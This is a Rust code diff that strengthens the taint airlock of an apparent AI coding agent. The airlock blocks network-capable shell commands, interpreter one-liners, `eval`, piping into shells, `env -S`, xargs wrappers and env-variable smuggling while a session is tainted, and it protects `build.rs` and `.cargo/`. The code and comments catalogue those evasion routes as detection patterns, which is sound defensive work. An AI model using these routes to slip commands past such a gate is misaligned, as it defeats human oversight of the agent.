@@ -62,9 +62,15 @@ pub struct SessionTaintState {
     pub provenance: Vec<String>,
     /// Monotonic per-handle interactive declassification generation (`P0 #3`),
     /// incremented whenever [`Self::declassify_by_interactive_user`] runs so
-    /// pre-clear [`crate::supervision::SubagentStartSpec`] snapshots can be fenced.
-    #[serde(skip)]
+    /// pre-clear [`crate::supervision::SubagentStartSpec`] snapshots can be fenced
+    /// and checkpoint saves can distinguish interactive declassification from silent
+    /// taint rollback.
+    #[serde(default, skip_serializing_if = "is_zero_u64")]
     declassification_generation: u64,
+}
+
+const fn is_zero_u64(v: &u64) -> bool {
+    *v == 0
 }
 
 impl PartialEq for SessionTaintState {
@@ -456,13 +462,95 @@ fn extract_read_candidates(tool: &str, args_opt: Option<&Value>) -> Vec<String> 
         | "analyze"
         | "tech_debt_report"
         | "code_metrics"
-        | "knowledge_auto_extract" => {
-            for key in ["path", "file_path", "file", "filename"] {
+        | "knowledge_auto_extract"
+        | "npm_scripts" => {
+            for key in [
+                "path",
+                "file_path",
+                "file",
+                "filename",
+                "directory",
+                "dir",
+                "root",
+            ] {
                 push_string_or_array_field(&mut out, args, key);
+            }
+        }
+        t if t.starts_with("lsp_") => {
+            for key in [
+                "file",
+                "file_path",
+                "path",
+                "filename",
+                "directory",
+                "dir",
+                "root",
+                "uri",
+            ] {
+                push_string_or_array_field(&mut out, args, key);
+            }
+        }
+        "code_map" => {
+            for key in [
+                "path",
+                "file_path",
+                "file",
+                "filename",
+                "directory",
+                "dir",
+                "root",
+            ] {
+                push_string_or_array_field(&mut out, args, key);
+            }
+            let mut raw_focus = Vec::new();
+            push_string_or_array_field(&mut raw_focus, args, "focus");
+            for focus in raw_focus {
+                let trimmed = focus.trim();
+                if trimmed.is_empty() {
+                    continue;
+                }
+                let looks_path_rooted = trimmed.starts_with('/')
+                    || trimmed.starts_with('~')
+                    || trimmed.starts_with('$')
+                    || trimmed.contains("://")
+                    || (trimmed.len() >= 2
+                        && trimmed.as_bytes()[0].is_ascii_alphabetic()
+                        && trimmed.as_bytes()[1] == b':');
+                if looks_path_rooted {
+                    out.push(trimmed.to_string());
+                } else {
+                    let norm = trimmed.replace("::", "/");
+                    out.push(norm.clone());
+                    let stripped = norm.trim_start_matches("src/").trim_start_matches('/');
+                    if !stripped.is_empty() {
+                        out.push(format!("src/{stripped}"));
+                    }
+                }
+            }
+        }
+        "graph_summary" | "hotspots" | "context_pack" | "impact" | "neighbors" | "test_map"
+        | "cycles" | "dups" => {
+            for key in [
+                "path",
+                "file_path",
+                "file",
+                "filename",
+                "directory",
+                "dir",
+                "root",
+            ] {
+                push_string_or_array_field(&mut out, args, key);
+            }
+            if let Some(id) = args.get("id").and_then(Value::as_str).map(str::trim) {
+                if id.contains('/') || id.contains('\\') || id.contains("..") || id.starts_with('~')
+                {
+                    out.push(id.to_string());
+                }
             }
         }
         "grep_search" => {
             push_string_or_array_field(&mut out, args, "path");
+            push_string_or_array_field(&mut out, args, "directory");
             push_string_or_array_field(&mut out, args, "include");
             if let (Some(base), Some(inc)) = (
                 args.get("path").and_then(Value::as_str),
@@ -475,6 +563,7 @@ fn extract_read_candidates(tool: &str, args_opt: Option<&Value>) -> Vec<String> 
         }
         "glob_find" => {
             push_string_or_array_field(&mut out, args, "path");
+            push_string_or_array_field(&mut out, args, "directory");
             push_string_or_array_field(&mut out, args, "pattern");
             if let (Some(base), Some(pat)) = (
                 args.get("path").and_then(Value::as_str),
@@ -485,24 +574,36 @@ fn extract_read_candidates(tool: &str, args_opt: Option<&Value>) -> Vec<String> 
                 }
             }
         }
-        "symbol_search" => push_string_or_array_field(&mut out, args, "path"),
+        "symbol_search" => {
+            for key in ["path", "file_path", "file", "directory", "dir"] {
+                push_string_or_array_field(&mut out, args, key);
+            }
+        }
         t if t.starts_with("vision_") => {
             for key in ["image_path", "image_a", "image_b", "path"] {
                 push_string_or_array_field(&mut out, args, key);
             }
         }
         "context_bulk_read" => {
-            for key in ["pattern", "path", "paths"] {
+            for key in ["pattern", "path", "paths", "directory"] {
                 push_string_or_array_field(&mut out, args, key);
             }
         }
-        "localize_issue" | "git_status" | "git_diff" => {
-            for key in ["repo_path", "path"] {
+        "localize_issue" | "git_status" | "git_diff" | "git_log" | "git_show" => {
+            for key in ["repo_path", "path", "file_path", "directory", "dir"] {
                 push_string_or_array_field(&mut out, args, key);
             }
         }
         "context_action" | "code_introspect" | "code_query" | "code_plan" | "code_diff_plan" => {
-            for key in ["target", "scope", "codebase_root", "target_file", "path"] {
+            for key in [
+                "target",
+                "scope",
+                "codebase_root",
+                "target_file",
+                "path",
+                "file_path",
+                "directory",
+            ] {
                 push_string_or_array_field(&mut out, args, key);
             }
         }
@@ -958,13 +1059,18 @@ pub fn check_taint_airlock(
         )),
         "computer_window" => check_computer_window_under_taint(args_opt.as_ref())
             .map_err(|reason| format_airlock_refusal(taint, tool, reason)),
-        "process_start" | "process_stop" | "process_restart" | "pty_shell" => Err(
-            format_airlock_refusal(
+        "process_start" | "process_stop" | "process_restart" | "pty_shell" => {
+            check_shell_or_process_under_taint(tool, args_opt.as_ref())
+                .map_err(|reason| format_airlock_refusal(taint, tool, &reason))?;
+            Err(format_airlock_refusal(
                 taint,
                 tool,
                 "host process and interactive PTY control is disabled while session taint is active",
-            ),
-        ),
+            ))
+        }
+        "cargo_test" | "cargo_run" | "cargo_check" | "cargo_clippy" | "cargo_build"
+        | "cargo_fmt" => check_cargo_tool_under_taint(tool, args_opt.as_ref())
+            .map_err(|reason| format_airlock_refusal(taint, tool, &reason)),
         "shell_exec" => check_shell_or_process_under_taint(tool, args_opt.as_ref())
             .map_err(|reason| format_airlock_refusal(taint, tool, &reason)),
         "file_write" | "file_edit" | "file_fim_edit" | "file_delete" | "file_multi_edit"
@@ -1215,11 +1321,59 @@ fn check_container_under_taint(
     }
     let cmd = extract_combined_command_text(args);
     if !cmd.is_empty() {
-        if let Some(reason) = detect_tainted_shell_violation(&cmd, 0) {
+        let env_map = extract_tool_env_map(args);
+        if let Some(reason) = detect_tainted_shell_violation_with_ctx(&cmd, &env_map, None, 0) {
             return Err(reason);
         }
     }
     Ok(())
+}
+
+fn check_cargo_tool_under_taint(
+    tool: &str,
+    args_opt: Option<&Value>,
+) -> std::result::Result<(), String> {
+    let Some(args) = args_opt else {
+        return Err(format!(
+            "malformed `{tool}` JSON arguments are refused under active taint"
+        ));
+    };
+    let Some(map) = args.as_object() else {
+        return Err(format!(
+            "flag-injecting or non-object `{tool}` arguments are blocked while session taint is active"
+        ));
+    };
+    let injects_flags = crate::safety::tool_metadata::cargo_call_injects_flags(tool, args)
+        || !map.values().all(|v| match v {
+            Value::String(s) => !s.trim_start().starts_with('-'),
+            Value::Bool(_) | Value::Null | Value::Number(_) => true,
+            _ => false,
+        });
+    if injects_flags {
+        return Err(format!(
+            "flag-injecting or non-object `{tool}` arguments are blocked while session taint is active"
+        ));
+    }
+    if tool == "cargo_fmt" {
+        // `rustfmt` never compiles or executes `build.rs` or proc-macros; keep it
+        // allowed when `--check` or workspace-confined (no path traversal or outside root).
+        let escapes_workspace = map.values().any(|v| {
+            v.as_str().is_some_and(|s| {
+                let t = s.trim();
+                t.starts_with('/') || t.starts_with('~') || t.contains("..") || t.contains('\\')
+            })
+        });
+        if escapes_workspace {
+            return Err(
+                "`cargo_fmt` targeting paths outside the workspace is blocked while session taint is active"
+                    .to_string(),
+            );
+        }
+        return Ok(());
+    }
+    Err(format!(
+        "`{tool}` compiles or executes project code (`build.rs`, proc-macros, or test binaries) that can open outbound network sockets and requires interactive user confirmation (`/taint clear`) while session taint is active"
+    ))
 }
 
 fn check_file_mutation_under_taint(
@@ -1279,43 +1433,25 @@ fn extract_patch_apply_paths(
     args: &Value,
     paths: &mut Vec<String>,
 ) -> std::result::Result<(), String> {
-    let Some(diff) = args
-        .get("diff")
-        .or_else(|| args.get("patch"))
-        .and_then(Value::as_str)
-    else {
-        return Err("missing `diff` string in patch_apply under active taint".to_string());
-    };
-    for line in diff.lines() {
-        if let Some(rest) = line
-            .strip_prefix("--- ")
-            .or_else(|| line.strip_prefix("+++ "))
-        {
-            let p = rest.split('\t').next().unwrap_or("").trim();
-            if p.starts_with('"') {
-                return Err("C-quoted patch header path is refused under active taint".to_string());
-            }
-            let stripped = p
-                .strip_prefix("a/")
-                .or_else(|| p.strip_prefix("b/"))
-                .unwrap_or(p);
-            if !stripped.is_empty() && stripped != "/dev/null" {
-                paths.push(stripped.to_string());
-            }
-        } else if let Some(rest) = ["copy from ", "copy to ", "rename from ", "rename to "]
-            .iter()
-            .find_map(|hdr| line.strip_prefix(hdr))
-        {
-            let p = rest.trim();
-            if p.starts_with('"') {
-                return Err(
-                    "C-quoted patch rename/copy path is refused under active taint".to_string(),
-                );
-            }
-            if !p.is_empty() {
-                paths.push(p.to_string());
+    let authoritative = crate::tools::patch_apply::extract_authoritative_patch_rel_targets(args)
+        .map_err(|e| format!("patch_apply diff rejected under active taint: {e}"))?;
+    for p in authoritative {
+        if !p.is_empty() && !paths.iter().any(|existing| existing == &p) {
+            paths.push(p);
+        }
+    }
+    if let Some(diff) = args.get("diff").and_then(Value::as_str) {
+        let (_, _, _, stat_targets) = crate::tools::patch_apply::parse_diff_stats(diff);
+        for p in stat_targets {
+            if !p.is_empty() && p != "/dev/null" && !paths.iter().any(|existing| existing == &p) {
+                paths.push(p);
             }
         }
+    }
+    if paths.is_empty() {
+        return Err(
+            "patch_apply diff yielded zero parsed target paths under active taint".to_string(),
+        );
     }
     Ok(())
 }
@@ -1338,10 +1474,16 @@ fn classify_protected_mutation_path(raw_path: &str) -> Option<&'static str> {
     if segments.contains(&".selfware") {
         return Some("`.selfware/` state");
     }
+    if segments.contains(&".cargo") {
+        return Some("`.cargo/` configuration");
+    }
     if segments.windows(2).any(|w| w == [".git", "hooks"]) {
         return Some("`.git/hooks/` hook");
     }
     let &basename = segments.last()?;
+    if basename == "build.rs" {
+        return Some("Cargo `build.rs` build script");
+    }
     if segments.contains(&".git") || basename == ".gitmodules" {
         return Some("`.git/` repository metadata");
     }
@@ -1429,6 +1571,31 @@ fn classify_protected_mutation_path(raw_path: &str) -> Option<&'static str> {
     None
 }
 
+fn extract_tool_env_map(args: &Value) -> std::collections::HashMap<String, String> {
+    let mut map = std::collections::HashMap::new();
+    if let Some(env_obj) = args.get("env").and_then(Value::as_object) {
+        for (k, v) in env_obj {
+            if let Some(s) = v.as_str() {
+                map.insert(k.clone(), s.to_string());
+            }
+        }
+    }
+    map
+}
+
+fn resolve_taint_cwd(args: &Value) -> Option<PathBuf> {
+    let raw = args.get("cwd").and_then(Value::as_str)?.trim();
+    if raw.is_empty() {
+        return None;
+    }
+    let p = Path::new(raw);
+    if p.is_absolute() {
+        Some(p.to_path_buf())
+    } else {
+        Some(crate::tools::workspace_root::anchor_path(p))
+    }
+}
+
 fn check_shell_or_process_under_taint(
     tool: &str,
     args_opt: Option<&Value>,
@@ -1439,13 +1606,18 @@ fn check_shell_or_process_under_taint(
         ));
     };
 
+    let env_map = extract_tool_env_map(args);
+    let cwd = resolve_taint_cwd(args);
+
     if tool == "pty_shell" {
         if let Some(shell_bin) = args
             .get("shell")
             .and_then(Value::as_str)
             .filter(|s| !s.trim().is_empty())
         {
-            if let Some(reason) = detect_tainted_shell_violation(shell_bin, 0) {
+            if let Some(reason) =
+                detect_tainted_shell_violation_with_ctx(shell_bin, &env_map, cwd.as_deref(), 0)
+            {
                 return Err(reason);
             }
         }
@@ -1455,26 +1627,59 @@ fn check_shell_or_process_under_taint(
     if cmd.trim().is_empty() {
         return Ok(());
     }
-    if let Some(reason) = detect_tainted_shell_violation(&cmd, 0) {
+
+    // Expand `$VAR` and `${VAR}` against tool-supplied `env` BEFORE scanning (`S-1`),
+    // and scan both raw and expanded forms so neither `$VAR` smuggling nor literal
+    // `$` markers evade inspection.
+    if let Some(reason) = detect_tainted_shell_violation_with_ctx(&cmd, &env_map, cwd.as_deref(), 0)
+    {
         return Err(reason);
     }
 
-    if let Some(env_map) = args.get("env").and_then(Value::as_object) {
-        let mut expanded = cmd.clone();
-        let mut changed = false;
-        for (k, v) in env_map {
-            if let Some(val) = v.as_str() {
-                let braced = format!("${{{k}}}");
-                let bare = format!("${k}");
-                if expanded.contains(&braced) || expanded.contains(&bare) {
-                    expanded = expanded.replace(&braced, val).replace(&bare, val);
-                    changed = true;
-                }
+    if !env_map.is_empty() {
+        let expanded = crate::tools::expand_shell_env_references(&cmd, &env_map);
+        if expanded != cmd {
+            if let Some(reason) =
+                detect_tainted_shell_violation_with_ctx(&expanded, &env_map, cwd.as_deref(), 0)
+            {
+                return Err(reason);
             }
         }
-        if changed {
-            if let Some(reason) = detect_tainted_shell_violation(&expanded, 0) {
-                return Err(reason);
+        // Also inspect tool-supplied `env` values directly so `os.environ["X"]` /
+        // `process.env.X` / `eval "$X"` payloads cannot hide network sinks in `env`.
+        let cmd_low = cmd.to_ascii_lowercase();
+        let invokes_interp_or_shell = [
+            "python",
+            "node",
+            "deno",
+            "bun",
+            "ruby",
+            "perl",
+            "php",
+            "lua",
+            "sh",
+            "bash",
+            "zsh",
+            "eval",
+            "pwsh",
+            "powershell",
+        ]
+        .iter()
+        .any(|m| cmd_low.contains(m));
+        for (k, val) in &env_map {
+            if let Some(reason) =
+                detect_tainted_shell_violation_with_ctx(val, &env_map, cwd.as_deref(), 1)
+            {
+                return Err(format!(
+                    "environment variable `{k}` violated taint gate: {reason}"
+                ));
+            }
+            if invokes_interp_or_shell
+                && interpreter_payload_uses_network(&val.to_ascii_lowercase())
+            {
+                return Err(format!(
+                    "environment variable `{k}` carries interpreter network/socket primitives blocked while session taint is active"
+                ));
             }
         }
     }
@@ -1517,15 +1722,25 @@ fn extract_command_substitutions(cmd: &str) -> Vec<String> {
             i += 1;
             continue;
         }
-        if !in_single && c == '$' && i + 1 < chars.len() && chars[i + 1].1 == '(' {
-            let start = chars[i + 2].0;
+        let is_dollar_paren =
+            !in_single && c == '$' && i + 1 < chars.len() && chars[i + 1].1 == '(';
+        let is_proc_sub = !in_single
+            && matches!(c, '<' | '>')
+            && (i == 0 || chars[i - 1].1 != c)
+            && i + 1 < chars.len()
+            && chars[i + 1].1 == '(';
+        if is_dollar_paren || is_proc_sub {
+            let start = chars.get(i + 2).map_or(cmd.len(), |(idx, _)| *idx);
             let mut depth = 1usize;
+            let mut sub_single = false;
             i += 2;
             let mut end = cmd.len();
             while i < chars.len() {
-                if chars[i].1 == '(' && chars[i - 1].1 != '\\' {
+                if chars[i].1 == '\'' && chars[i - 1].1 != '\\' {
+                    sub_single = !sub_single;
+                } else if !sub_single && chars[i].1 == '(' && chars[i - 1].1 != '\\' {
                     depth += 1;
-                } else if chars[i].1 == ')' && chars[i - 1].1 != '\\' {
+                } else if !sub_single && chars[i].1 == ')' && chars[i - 1].1 != '\\' {
                     depth -= 1;
                     if depth == 0 {
                         end = chars[i].0;
@@ -1561,12 +1776,16 @@ fn extract_command_substitutions(cmd: &str) -> Vec<String> {
     subs
 }
 
-fn split_shell_pipeline_segments(cmd: &str) -> Vec<&str> {
+fn split_shell_pipeline_segments_with_pipe(cmd: &str) -> Vec<(&str, bool)> {
     let mut parts = Vec::new();
     let bytes = cmd.as_bytes();
     let mut start = 0usize;
     let mut i = 0usize;
     let mut quote: u8 = 0;
+    let mut in_backtick = false;
+    let mut cmd_sub_depth = 0usize;
+    let mut next_is_piped = false;
+    let mut piped_subshell_depth = 0usize;
 
     while i < bytes.len() {
         let b = bytes[i];
@@ -1585,41 +1804,85 @@ fn split_shell_pipeline_segments(cmd: &str) -> Vec<&str> {
             i += 2;
             continue;
         }
+        if in_backtick {
+            if b == b'`' {
+                in_backtick = false;
+            }
+            i += 1;
+            continue;
+        }
+        if b == b'`' {
+            in_backtick = true;
+            i += 1;
+            continue;
+        }
         if b == b'\'' || b == b'"' {
             quote = b;
             i += 1;
             continue;
         }
+        if matches!(b, b'$' | b'<' | b'>') && i + 1 < bytes.len() && bytes[i + 1] == b'(' {
+            cmd_sub_depth += 1;
+            i += 2;
+            continue;
+        }
+        if cmd_sub_depth > 0 {
+            if b == b'(' {
+                cmd_sub_depth += 1;
+            } else if b == b')' {
+                cmd_sub_depth -= 1;
+            }
+            i += 1;
+            continue;
+        }
+
+        if b == b'(' && (next_is_piped || piped_subshell_depth > 0) {
+            piped_subshell_depth += 1;
+        } else if b == b')' && piped_subshell_depth > 0 {
+            piped_subshell_depth -= 1;
+        }
+
+        let seg_piped = next_is_piped || piped_subshell_depth > 0;
+
         if b == b';' || b == b'\n' || b == b'\r' {
             if start < i {
-                parts.push(&cmd[start..i]);
+                parts.push((&cmd[start..i], seg_piped));
             }
             start = i + 1;
+            next_is_piped = false;
         } else if (b == b'|' || b == b'&') && i + 1 < bytes.len() && bytes[i + 1] == b {
             if start < i {
-                parts.push(&cmd[start..i]);
+                parts.push((&cmd[start..i], seg_piped));
             }
             start = i + 2;
+            next_is_piped = false;
             i += 1;
         } else if b == b'|' {
             if start < i {
-                parts.push(&cmd[start..i]);
+                parts.push((&cmd[start..i], seg_piped));
             }
-            start = i + 1;
+            if i + 1 < bytes.len() && bytes[i + 1] == b'&' {
+                start = i + 2;
+                i += 1;
+            } else {
+                start = i + 1;
+            }
+            next_is_piped = true;
         } else if b == b'&' {
             let prev_redir = i > 0 && (bytes[i - 1] == b'>' || bytes[i - 1] == b'<');
             let next_redir = i + 1 < bytes.len() && bytes[i + 1] == b'>';
             if !prev_redir && !next_redir {
                 if start < i {
-                    parts.push(&cmd[start..i]);
+                    parts.push((&cmd[start..i], seg_piped));
                 }
                 start = i + 1;
+                next_is_piped = false;
             }
         }
         i += 1;
     }
     if start < bytes.len() {
-        parts.push(&cmd[start..]);
+        parts.push((&cmd[start..], next_is_piped || piped_subshell_depth > 0));
     }
     parts
 }
@@ -1683,7 +1946,11 @@ fn executable_basename(token: &str) -> String {
         .next()
         .unwrap_or(&norm)
         .to_ascii_lowercase();
-    base.strip_suffix(".exe").unwrap_or(&base).to_string()
+    base.strip_suffix(".exe")
+        .or_else(|| base.strip_suffix(".cmd"))
+        .or_else(|| base.strip_suffix(".bat"))
+        .unwrap_or(&base)
+        .to_string()
 }
 
 fn is_env_assignment_word(word: &str) -> bool {
@@ -1704,7 +1971,7 @@ fn is_env_assignment_word(word: &str) -> bool {
 fn unwrap_command_wrappers(words: &[String]) -> Option<usize> {
     let mut idx = 0usize;
     while idx < words.len() {
-        while idx < words.len() && is_env_assignment_word(&words[idx]) {
+        while idx < words.len() && (is_env_assignment_word(&words[idx]) || words[idx] == "{") {
             idx += 1;
         }
         if idx >= words.len() {
@@ -1712,11 +1979,28 @@ fn unwrap_command_wrappers(words: &[String]) -> Option<usize> {
         }
         let prog = executable_basename(&words[idx]);
         match prog.as_str() {
+            "busybox" => {
+                idx += 1;
+                while idx < words.len() && words[idx].starts_with('-') {
+                    idx += 1;
+                }
+            }
             "env" => {
+                let env_idx = idx;
                 idx += 1;
                 while idx < words.len() {
                     let w = words[idx].as_str();
-                    if matches!(w, "-u" | "-C" | "--unset" | "--chdir") {
+                    if w == "-S"
+                        || w == "--split-string"
+                        || w.starts_with("-S")
+                        || w.starts_with("--split-string=")
+                    {
+                        return Some(env_idx);
+                    }
+                    if matches!(
+                        w,
+                        "-u" | "-C" | "-P" | "-a" | "--unset" | "--chdir" | "--argv0"
+                    ) {
                         idx += 2;
                     } else if w == "--" {
                         idx += 1;
@@ -1811,12 +2095,47 @@ fn unwrap_command_wrappers(words: &[String]) -> Option<usize> {
     None
 }
 
+#[allow(dead_code)]
 fn detect_tainted_shell_violation(cmd: &str, depth: usize) -> Option<String> {
+    detect_tainted_shell_violation_with_ctx(cmd, &std::collections::HashMap::new(), None, depth)
+}
+
+fn harvest_taint_inline_env(
+    words: &[String],
+    env_map: &mut std::collections::HashMap<String, String>,
+) {
+    let mut start = 0usize;
+    if words
+        .first()
+        .is_some_and(|w| matches!(w.as_str(), "export" | "local" | "readonly"))
+    {
+        start = 1;
+    }
+    for w in &words[start..] {
+        if is_env_assignment_word(w) {
+            if let Some((k, v)) = w.split_once('=') {
+                env_map.insert(k.to_string(), v.to_string());
+            }
+        } else if start == 0 {
+            break;
+        }
+    }
+}
+
+fn detect_tainted_shell_violation_with_ctx(
+    raw_cmd: &str,
+    env_map: &std::collections::HashMap<String, String>,
+    cwd: Option<&Path>,
+    depth: usize,
+) -> Option<String> {
     if depth > MAX_SHELL_RECURSION_DEPTH {
         return Some(
             "deeply nested shell evaluation is blocked while session taint is active".to_string(),
         );
     }
+
+    let expanded_cmd = crate::tools::expand_shell_env_references(raw_cmd, env_map);
+    let cmd = expanded_cmd.as_str();
 
     let lower = cmd.to_ascii_lowercase();
     for raw_pat in [
@@ -1837,21 +2156,39 @@ fn detect_tainted_shell_violation(cmd: &str, depth: usize) -> Option<String> {
     }
 
     for sub in extract_command_substitutions(cmd) {
-        if let Some(reason) = detect_tainted_shell_violation(&sub, depth + 1) {
+        if let Some(reason) = detect_tainted_shell_violation_with_ctx(&sub, env_map, cwd, depth + 1)
+        {
             return Some(reason);
         }
     }
 
-    for seg in split_shell_pipeline_segments(cmd) {
+    let mut effective_env = env_map.clone();
+    for (seg, piped_stdin) in split_shell_pipeline_segments_with_pipe(cmd) {
         let trimmed = seg.trim();
-        if trimmed.is_empty() {
+        if trimmed.is_empty() || trimmed.starts_with('#') {
             continue;
         }
-        let words = tokenize_shell_segment(trimmed);
+        let mut words = tokenize_shell_segment(trimmed);
         if words.is_empty() {
             continue;
         }
-        if let Some(reason) = check_segment_words_under_taint(&words, trimmed, depth) {
+        harvest_taint_inline_env(&words, &mut effective_env);
+        let seg_expanded;
+        let seg_for_scan = if !effective_env.is_empty() && trimmed.contains('$') {
+            seg_expanded = crate::tools::expand_shell_env_references(trimmed, &effective_env);
+            words = tokenize_shell_segment(&seg_expanded);
+            seg_expanded.as_str()
+        } else {
+            trimmed
+        };
+        if let Some(reason) = check_segment_words_under_taint_with_pipe(
+            &words,
+            seg_for_scan,
+            piped_stdin,
+            &effective_env,
+            cwd,
+            depth,
+        ) {
             return Some(reason);
         }
     }
@@ -2002,13 +2339,88 @@ fn interpreter_payload_uses_network(payload_lower: &str) -> bool {
 fn check_segment_words_under_taint(
     words: &[String],
     raw_seg: &str,
+    env_map: &std::collections::HashMap<String, String>,
+    cwd: Option<&Path>,
     depth: usize,
 ) -> Option<String> {
+    check_segment_words_under_taint_with_pipe(words, raw_seg, false, env_map, cwd, depth)
+}
+
+fn check_segment_words_under_taint_with_pipe(
+    raw_words: &[String],
+    raw_seg: &str,
+    piped_stdin: bool,
+    env_map: &std::collections::HashMap<String, String>,
+    cwd: Option<&Path>,
+    depth: usize,
+) -> Option<String> {
+    let argv_words = strip_input_redirections_from_words(raw_words);
+    let words = if argv_words.is_empty() {
+        raw_words
+    } else {
+        argv_words.as_slice()
+    };
     let Some(cmd_idx) = unwrap_command_wrappers(words) else {
-        return check_shell_protected_file_mutation(words, raw_seg, "");
+        return check_shell_protected_file_mutation(raw_words, raw_seg, "");
     };
     let tail = &words[cmd_idx..];
-    let prog = executable_basename(&tail[0]);
+    let raw_prog = tail[0].as_str();
+    let prog = executable_basename(raw_prog);
+    let wrapped_by_xargs = words[..cmd_idx]
+        .iter()
+        .any(|w| executable_basename(w) == "xargs");
+
+    if raw_prog.contains("$(") || raw_prog.contains('`') || raw_prog.starts_with('$') {
+        return Some(format!(
+            "dynamic shell command indirection `{raw_prog}` is blocked while session taint is active"
+        ));
+    }
+
+    if prog == "env" {
+        return Some(
+            "shell `env -S` / `--split-string` dynamic command execution is blocked while session taint is active"
+                .to_string(),
+        );
+    }
+
+    let is_shell = matches!(
+        prog.as_str(),
+        "sh" | "bash"
+            | "zsh"
+            | "dash"
+            | "ksh"
+            | "ash"
+            | "fish"
+            | "csh"
+            | "tcsh"
+            | "pwsh"
+            | "powershell"
+            | "cmd"
+    );
+    let is_interp = is_script_interpreter(&prog);
+    let is_eval_or_source = prog == "eval" || matches!(raw_prog, "." | "source");
+    let is_direct_script =
+        !is_shell && !is_interp && is_direct_workspace_script_invocation(raw_prog);
+
+    if wrapped_by_xargs && (is_shell || is_interp || is_eval_or_source || is_direct_script) {
+        return Some(format!(
+            "`xargs` invoking `{prog}` dynamic code execution is blocked while session taint is active"
+        ));
+    }
+
+    if piped_stdin && (is_shell || is_interp || is_eval_or_source || is_direct_script) {
+        return Some(format!(
+            "piping stdin into `{prog}` is blocked while session taint is active"
+        ));
+    }
+
+    if (is_shell || is_interp || is_eval_or_source || is_direct_script)
+        && has_unquoted_heredoc_or_inline_stdin(raw_seg)
+    {
+        return Some(format!(
+            "heredoc or inline stdin redirection into `{prog}` is blocked while session taint is active"
+        ));
+    }
 
     if SHELL_NETWORK_BINARIES.contains(&prog.as_str()) {
         return Some(format!(
@@ -2025,26 +2437,37 @@ fn check_segment_words_under_taint(
         ));
     }
 
-    if prog == "eval" && tail.len() > 1 {
-        let joined = tail[1..].join(" ");
-        return detect_tainted_shell_violation(&joined, depth + 1);
+    if prog == "eval" {
+        return Some(
+            "shell `eval` dynamic code execution is blocked while session taint is active"
+                .to_string(),
+        );
     }
 
-    if matches!(
-        prog.as_str(),
-        "sh" | "bash"
-            | "zsh"
-            | "dash"
-            | "ksh"
-            | "ash"
-            | "fish"
-            | "csh"
-            | "tcsh"
-            | "pwsh"
-            | "powershell"
-            | "cmd"
-    ) {
-        if let Some(reason) = check_nested_shell_invocation(&prog, &tail[1..], depth) {
+    // `source foo.sh` / `. foo.sh` (`S-1`): read and scan the sourced script file!
+    if matches!(raw_prog, "." | "source") {
+        let Some(script_arg) = tail[1..].iter().find(|a| a.as_str() != "--") else {
+            return Some(
+                "shell `source` without an explicit readable script path is blocked while session taint is active"
+                    .to_string(),
+            );
+        };
+        if let Some(reason) = scan_tainted_script_file(script_arg, env_map, cwd, true, depth + 1) {
+            return Some(reason);
+        }
+    }
+
+    if is_shell {
+        for redir_target in extract_all_input_redirection_files(raw_seg) {
+            if let Some(reason) =
+                scan_tainted_script_file(&redir_target, env_map, cwd, true, depth + 1)
+            {
+                return Some(reason);
+            }
+        }
+        if let Some(reason) =
+            check_nested_shell_invocation(&prog, &tail[1..], raw_seg, env_map, cwd, depth)
+        {
             return Some(reason);
         }
     }
@@ -2058,9 +2481,13 @@ fn check_segment_words_under_taint(
                     .cloned()
                     .collect();
                 if !sub.is_empty() {
-                    if let Some(reason) =
-                        check_segment_words_under_taint(&sub, &sub.join(" "), depth + 1)
-                    {
+                    if let Some(reason) = check_segment_words_under_taint(
+                        &sub,
+                        &sub.join(" "),
+                        env_map,
+                        cwd,
+                        depth + 1,
+                    ) {
                         return Some(reason);
                     }
                 }
@@ -2078,45 +2505,646 @@ fn check_segment_words_under_taint(
         return Some(reason);
     }
 
-    if is_script_interpreter(&prog) {
+    if is_interp {
         let joined_lower = format!("{} {}", tail.join(" "), raw_seg).to_ascii_lowercase();
         if interpreter_payload_uses_network(&joined_lower) {
             return Some(format!(
                 "`{prog}` socket/HTTP network one-liner is blocked while session taint is active"
             ));
         }
+        for redir_target in extract_all_input_redirection_files(raw_seg) {
+            if let Some(reason) =
+                scan_tainted_script_file(&redir_target, env_map, cwd, false, depth + 1)
+            {
+                return Some(reason);
+            }
+        }
+        if let Some(reason) = check_interpreter_script_args_under_taint(
+            &prog,
+            &tail[1..],
+            raw_seg,
+            env_map,
+            cwd,
+            depth,
+        ) {
+            return Some(reason);
+        }
+    } else if is_direct_script {
+        if let Some(reason) = scan_tainted_script_file(raw_prog, env_map, cwd, true, depth + 1) {
+            return Some(reason);
+        }
     }
 
-    check_shell_protected_file_mutation(tail, raw_seg, &prog)
+    check_shell_protected_file_mutation(raw_words, raw_seg, &prog)
 }
 
-fn check_nested_shell_invocation(prog: &str, args: &[String], depth: usize) -> Option<String> {
+fn check_nested_shell_invocation(
+    prog: &str,
+    args: &[String],
+    raw_seg: &str,
+    env_map: &std::collections::HashMap<String, String>,
+    cwd: Option<&Path>,
+    depth: usize,
+) -> Option<String> {
     let mut i = 0usize;
+    let mut end_of_opts = false;
     while i < args.len() {
-        let low = args[i].to_ascii_lowercase();
-        if matches!(
-            low.as_str(),
-            "-encodedcommand" | "-enc" | "-ec" | "--encodedcommand"
-        ) && matches!(prog, "pwsh" | "powershell")
-        {
+        let arg = args[i].as_str();
+        let low = arg.to_ascii_lowercase();
+        if !end_of_opts && arg == "--" {
+            end_of_opts = true;
+            i += 1;
+            continue;
+        }
+        if !end_of_opts {
+            if matches!(
+                low.as_str(),
+                "-encodedcommand" | "-enc" | "-ec" | "--encodedcommand"
+            ) && matches!(prog, "pwsh" | "powershell")
+            {
+                return Some(format!(
+                    "`{prog} {}` encoded command execution is blocked while session taint is active",
+                    args[i]
+                ));
+            }
+            let is_c_flag = matches!(low.as_str(), "-c" | "/c" | "-command" | "--command")
+                || (low.starts_with('-') && !low.starts_with("--") && low.ends_with('c'));
+            if is_c_flag {
+                if i + 1 < args.len() {
+                    let payload = args[i + 1..].join(" ");
+                    if payload.contains("$(")
+                        || payload.contains('`')
+                        || raw_seg.contains("$(")
+                        || raw_seg.contains('`')
+                    {
+                        return Some(format!(
+                            "dynamic command substitution inside `{prog} {arg}` is blocked while session taint is active"
+                        ));
+                    }
+                    if let Some(reason) =
+                        detect_tainted_shell_violation_with_ctx(&payload, env_map, cwd, depth + 1)
+                    {
+                        return Some(reason);
+                    }
+                }
+                return None;
+            }
+            if matches!(low.as_str(), "-file" | "--file") {
+                let Some(script) = args.get(i + 1) else {
+                    return Some(format!(
+                        "`{prog} {arg}` without a readable script file is blocked while session taint is active"
+                    ));
+                };
+                return scan_tainted_script_file(script, env_map, cwd, true, depth + 1);
+            }
